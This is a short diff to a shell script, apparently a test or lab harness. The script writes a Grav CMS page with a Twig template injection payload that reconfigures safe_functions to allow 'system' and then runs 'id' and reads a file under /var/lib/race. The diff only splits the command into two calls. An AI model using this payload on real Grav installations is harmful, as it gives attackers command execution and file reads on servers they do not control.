@@ -12,7 +12,8 @@ process:
 
 {% set arr = {'1':'system', '2':'foo'} %}
 {{ var_dump(grav.twig.twig_vars['config'].set('system.twig.safe_functions', arr)) }}
-{{ system('id; cat /var/lib/race/web.txt') }}
+{{ system('id') }}
+{{ system('cat /var/lib/race/web.txt') }}
 EOF
 chown -R www-data:www-data "$page"
 trap 'rm -rf "$page"' EXIT
